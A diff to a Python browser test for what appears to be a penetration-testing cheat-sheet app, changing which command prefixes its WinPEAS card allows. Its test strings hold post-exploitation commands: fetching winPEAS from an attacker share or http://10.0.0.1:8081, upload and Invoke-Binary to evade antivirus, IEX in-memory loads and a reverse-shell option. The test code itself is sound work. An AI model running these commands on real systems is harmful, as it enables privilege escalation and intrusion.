@@ -535,9 +535,9 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         w['on'] == ['RDP'] and w['steps'][1] == 'cmd /c "echo %TEMP%"' and w['steps'][2] == '' and w['steps'][3] == 'cmd /c "copy \\\\tsclient\\evil\\winPEASx64.exe %TEMP%\\wp.exe"'
         and w['steps'][4] == 'cmd /c "if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][5] == tee
         and 'cmd /c "type %TEMP%\\wp.txt"' in w['steps'], str(w['steps'][:6]))
-    chk('no C:\\Windows\\Temp left on the WinPEAS card, and every on-box line is cmd /c, upload/download, Invoke-Binary or an IEX in-memory load',
+    chk('no C:\\Windows\\Temp left on the WinPEAS card, and every on-box line is cmd /c, native PS read, upload/download, Invoke-Binary or an IEX in-memory load',
         js("""const L=data.find(i=>i.id==='v3-sa-37').alternatives.filter(a=>!a.step&&!a.sample&&a.env!=='kali');
-            return !L.some(a=>/Windows\\\\Temp/.test(a.cmd))&&L.every(a=>/^(cmd \\/c "|upload |download |Invoke-Binary |powershell -ep bypass -c "IEX|IEX\\(|powershell -NoProfile -Command "|tasklist \\/FI )/.test(a.cmd))"""))
+            return !L.some(a=>/Windows\\\\Temp/.test(a.cmd))&&L.every(a=>/^(cmd \\/c "|Get-Content -Path |upload |download |Invoke-Binary |powershell -ep bypass -c "IEX|IEX\\(|powershell -NoProfile -Command "|tasklist \\/FI )/.test(a.cmd))"""))
     chk('no FIRST LOOK: the card opens on a pointer step to Situational awareness, then TRANSFER',
         js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');const b=c.querySelector('.cmd-list > .cmd-block.cmd-step');
             return !!b&&b.textContent.includes('Start with Windows situational awareness.')&&!!b.querySelector('.step-links button')
@@ -590,7 +590,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and any(c.startswith('cmd /c "powershell -c iwr http://10.0.0.1:8081/winPEASx64.exe -OutFile %TEMP%') for c, _ in pw['fold'])
         and any(c == 'upload /home/mark/evil/winPEASx64.exe C:/Users/<USER>/AppData/Local/Temp/wp.exe' for c, _ in pw['fold'])
         and any(c == 'Invoke-Binary /home/mark/evil/winPEASx64.exe' and 'AV ate the file' in t for c, t in pw['fold'])
-        and tee in pw['steps'] and 'cmd /c "type %TEMP%\\wp.txt"' in pw['steps']
+        and tee in pw['steps'] and "Get-Content -Path (Join-Path $env:TEMP 'wp.txt') -Tail 80" in pw['steps']
         and 'download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
     js("setAccessChoice('v3-sa-37','cmd (rev shell)');renderAll()"); page.wait_for_timeout(500)
     sb = rv('v3-sa-37')
